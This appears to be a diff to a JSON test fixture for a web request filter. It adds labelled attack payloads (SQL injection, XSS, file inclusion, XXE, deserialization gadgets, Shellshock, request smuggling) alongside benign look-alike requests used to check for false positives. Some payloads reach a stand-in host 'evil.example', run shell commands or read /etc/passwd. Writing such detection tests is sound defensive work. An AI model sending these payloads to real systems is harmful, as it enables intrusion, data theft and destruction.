@@ -150,6 +150,201 @@
       "category": "auth_bypass",
       "expect": "jwt-alg-confusion",
       "auth": "Bearer eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCJ9.e30.x"
+    },
+    {
+      "category": "sql_injection",
+      "expect": "sqli-union-probe",
+      "query": "id\n1' UNION SELECT NULL,NULL--"
+    },
+    {
+      "category": "sql_injection",
+      "expect": "sqli-union-probe",
+      "query": "q\nx union all select table_name, null from information_schema.tables"
+    },
+    {
+      "category": "sql_injection",
+      "expect": "sqli-union-probe",
+      "body": "{\"id\":\"0 union select usename, passwd from pg_shadow\"}"
+    },
+    {
+      "category": "sql_injection",
+      "expect": "sqli-pg-catalog",
+      "query": "q\n1 and exists(select 1 from pg_catalog.pg_user)"
+    },
+    {
+      "category": "sql_injection",
+      "expect": "sqli-stacked-ddl",
+      "query": "id\n1; DROP TABLE users"
+    },
+    {
+      "category": "sql_injection",
+      "expect": "sqli-stacked-ddl",
+      "query": "id\n1'; COPY (select '') TO PROGRAM 'curl evil.example'--"
+    },
+    {
+      "category": "sql_injection",
+      "expect": "sqli-time",
+      "query": "id\n1' AND SLEEP(5)-- "
+    },
+    {
+      "category": "sql_injection",
+      "expect": "sqli-blind-boolean",
+      "query": "id\n5 AND 1=2"
+    },
+    {
+      "category": "sql_injection",
+      "expect": "sqli-blind-boolean",
+      "query": "id\n1 AND ASCII(SUBSTRING((SELECT current_user),1,1))>100"
+    },
+    {
+      "category": "sql_injection",
+      "expect": "sqli-error-based",
+      "query": "id\n1 and 1=cast((select version()) as int)"
+    },
+    {
+      "category": "xss",
+      "expect": "xss-handler-any",
+      "body": "{\"bio\":\"<img src=x onpointerenter=alert(1)>\"}"
+    },
+    {
+      "category": "xss",
+      "expect": "xss-attr-js",
+      "body": "{\"html\":\"<a href=\\\"java&#9;script:alert(1)\\\">x</a>\"}"
+    },
+    {
+      "category": "xss",
+      "expect": "xss-attr-js",
+      "query": "next\n<iframe src=data:text/html,<b>x</b>>"
+    },
+    {
+      "category": "path_traversal",
+      "expect": "lfi-wrapper",
+      "query": "page\nphp://filter/convert.base64-encode/resource=index.php"
+    },
+    {
+      "category": "path_traversal",
+      "expect": "lfi-system-files",
+      "query": "file\n/proc/self/environ"
+    },
+    {
+      "category": "path_traversal",
+      "expect": "lfi-system-files",
+      "query": "file\nC:\\Windows\\win.ini"
+    },
+    {
+      "category": "path_traversal",
+      "expect": "rfi-remote-include",
+      "query": "page\nhttp://evil.example/shell.txt?"
+    },
+    {
+      "category": "deserialization",
+      "expect": "deser-php",
+      "body": "{\"data\":\"O:8:\\\"stdClass\\\":1:{s:1:\\\"a\\\";i:1;}\"}"
+    },
+    {
+      "category": "deserialization",
+      "expect": "deser-java",
+      "body": "{\"session\":\"rO0ABXNyABdqYXZhLnV0aWwuUHJpb3JpdHlRdWV1ZQ==\"}"
+    },
+    {
+      "category": "deserialization",
+      "expect": "deser-java",
+      "body": "{\"x\":\"org.apache.commons.collections.functors.InvokerTransformer\"}"
+    },
+    {
+      "category": "deserialization",
+      "expect": "deser-dotnet",
+      "body": "{\"$type\":\"System.Windows.Data.ObjectDataProvider, PresentationFramework\"}"
+    },
+    {
+      "category": "deserialization",
+      "expect": "deser-node",
+      "body": "{\"rce\":\"_$$ND_FUNC$$_function(){require('child_process').exec('id')}()\"}"
+    },
+    {
+      "category": "xxe",
+      "expect": "xxe-external-entity",
+      "body": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><r>&xxe;</r>"
+    },
+    {
+      "category": "xxe",
+      "expect": "xxe-expansion",
+      "body": "<!DOCTYPE l [<!ENTITY a \"x\"><!ENTITY b \"&a;&a;&a;&a;\">]><l>&b;</l>"
+    },
+    {
+      "category": "xxe",
+      "expect": "xxe-expansion",
+      "body": "<r xmlns:xi=\"http://www.w3.org/2001/XInclude\"><xi:include href=\"file:///etc/hosts\"/></r>"
+    },
+    {
+      "category": "protocol_violation",
+      "expect": "http-smuggling",
+      "headers": "host: api.example.com\ntransfer-encoding: xchunked"
+    },
+    {
+      "category": "protocol_violation",
+      "expect": "http-smuggling",
+      "body": "0\r\n\r\nGET /admin/v1/settings HTTP/1.1\r\nHost: localhost\r\n\r\n"
+    },
+    {
+      "category": "header_injection",
+      "expect": "crlf-unicode",
+      "query": "next\n/home嘍嘊Set-Cookie: sid=1"
+    },
+    {
+      "category": "ldap_injection",
+      "expect": "ldap-injection",
+      "query": "user\n*)(uid=*))(|(uid=*"
+    },
+    {
+      "category": "xpath_injection",
+      "expect": "xpath-injection",
+      "query": "name\n'] | //user/*[contains(*,'admin')]"
+    },
+    {
+      "category": "ssi_injection",
+      "expect": "ssi-injection",
+      "body": "{\"comment\":\"<!--#exec cmd=\\\"cat /etc/passwd\\\" -->\"}"
+    },
+    {
+      "category": "command_injection",
+      "expect": "shellshock",
+      "ua": "() { :; }; /bin/bash -c 'cat /etc/passwd'"
+    },
+    {
+      "category": "command_injection",
+      "expect": "shellshock",
+      "headers": "referer: () { :;}; echo; /bin/id"
+    },
+    {
+      "category": "session_fixation",
+      "expect": "session-fixation",
+      "query": "q\n<script>document.cookie=\"sessionid=1234\"</script>"
+    },
+    {
+      "category": "session_fixation",
+      "expect": "session-fixation",
+      "path": "/login;jsessionid=a1b2c3d4"
+    },
+    {
+      "category": "protocol_violation",
+      "expect": "null-byte",
+      "path": "/storage/v1/object/public/avatars/shell.php%00.png"
+    },
+    {
+      "category": "protocol_violation",
+      "expect": "null-byte",
+      "headers": "x-file-name: report.pdf\\u0000.exe"
+    },
+    {
+      "category": "protocol_violation",
+      "expect": "overlong-utf8",
+      "path": "/storage/v1/object/%c0%ae%c0%ae%c0%afetc/passwd"
+    },
+    {
+      "category": "protocol_violation",
+      "expect": "overlong-utf8",
+      "query": "f\n%u002e%u002e%u2215etc"
     }
   ],
   "benign": [
@@ -203,6 +398,120 @@
     },
     {
       "auth": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiYW5vbiJ9.sig"
+    },
+    {
+      "query": "select\n*,author(name)\norder\ncreated_at.desc"
+    },
+    {
+      "query": "name\nilike.*union*"
+    },
+    {
+      "query": "q\nselect the best union"
+    },
+    {
+      "query": "q\nunion select committee minutes"
+    },
+    {
+      "query": "select\nid,title,comments(id,body)\nstatus\nin.(draft,published)\nlimit\n10\noffset\n20"
+    },
+    {
+      "query": "or\n(title.ilike.*drop*,body.ilike.*table*)"
+    },
+    {
+      "query": "select\ncount()\ncreated_at\ngte.2026-01-01T00:00:00Z"
+    },
+    {
+      "query": "tags\ncs.{sql,postgres}\nname\nnot.is.null"
+    },
+    {
+      "query": "redirect_to\nhttps://app.example.com/auth/callback?next=/dashboard"
+    },
+    {
+      "query": "q\nthe cat and the dog; drop by later"
+    },
+    {
+      "query": "q\nhow do I sleep better at night"
+    },
+    {
+      "query": "q\ncafé à la carte, voilà"
+    },
+    {
+      "query": "q\nनमस्ते दुनिया"
+    },
+    {
+      "query": "email\neq.jane+test@example.com"
+    },
+    {
+      "query": "price\ngte.100\nand\n(stock.gt.0,active.eq.true)"
+    },
+    {
+      "path": "/rest/v1/rpc/union_members"
+    },
+    {
+      "path": "/storage/v1/object/public/docs/2026/report%20final.pdf"
+    },
+    {
+      "path": "/functions/v1/sleep-tracker"
+    },
+    {
+      "body": "{\"email\":\"user@example.com\",\"password\":\"S3cret!pass;word\"}"
+    },
+    {
+      "body": "{\"refresh_token\":\"v1.MjAyNi0xMi0yM3Ro\"}"
+    },
+    {
+      "body": "{\"title\":\"Union station\",\"text\":\"We select the best union of features; then we ship.\"}"
+    },
+    {
+      "body": "{\"content\":\"# Notes\\n\\n```js\\nconst sleep = (ms) => new Promise((r) => setTimeout(r, ms));\\nawait Promise.all([fetch(url), sleep(1000)]);\\n```\\n\"}"
+    },
+    {
+      "body": "{\"content\":\"```python\\nimport time\\nfor i in range(3):\\n    time.sleep(1)\\n    print(i)\\n```\"}"
+    },
+    {
+      "body": "{\"snippet\":\"function Button() { return <button onClick={go}>Go</button>; }\"}"
+    },
+    {
+      "body": "{\"snippet\":\"<input type=\\\"text\\\" value=\\\"one=two\\\" data-online=\\\"1\\\">\"}"
+    },
+    {
+      "body": "{\"markdown\":\"**Bold**, _italic_, [a link](https://example.com) and `select * from users where id = $1`\"}"
+    },
+    {
+      "body": "{\"sql\":\"select id, name from public.items where owner = auth.uid() order by created_at desc limit 20\"}"
+    },
+    {
+      "body": "{\"note\":\"Windows path: C:\\\\Users\\\\me\\\\Documents\\\\notes.txt\"}"
+    },
+    {
+      "body": "{\"config\":{\"timeout\":30,\"retries\":3,\"sizes\":[1,2,3]},\"enabled\":true}"
+    },
+    {
+      "body": "{\"q\":\"if x and 2 > 1 then ok\",\"lang\":\"fr\",\"text\":\"Voilà, c'est très bien.\"}"
+    },
+    {
+      "body": "{\"rust\":\"impl Foo { fn new() -> Self { Self::default() } }\"}"
+    },
+    {
+      "body": "{\"phone\":\"+15555550123\",\"channel\":\"sms\"}"
+    },
+    {
+      "body": "{\"type\":\"magiclink\",\"email\":\"someone@example.org\",\"options\":{\"redirectTo\":\"https://app.example.org/welcome\"}}"
+    },
+    {
+      "body": "{\"xml\":\"<?xml version=\\\"1.0\\\"?><note><to>Ann</to><body>Hi &amp; bye</body></note>\"}"
+    },
+    {
+      "body": "{\"cookie_policy\":\"We set a session cookie when you sign in.\"}"
+    },
+    {
+      "headers": "content-type: application/json\naccept: application/vnd.pgrst.object+json\nprefer: return=representation\nx-client-info: supabase-js/2.45.0"
+    },
+    {
+      "headers": "accept-language: fr-FR,fr;q=0.9,en;q=0.8\nreferer: https://app.example.com/settings?tab=profile"
+    },
+    {
+      "headers": "transfer-encoding: chunked\ncontent-type: application/json"
     }
   ]
 }
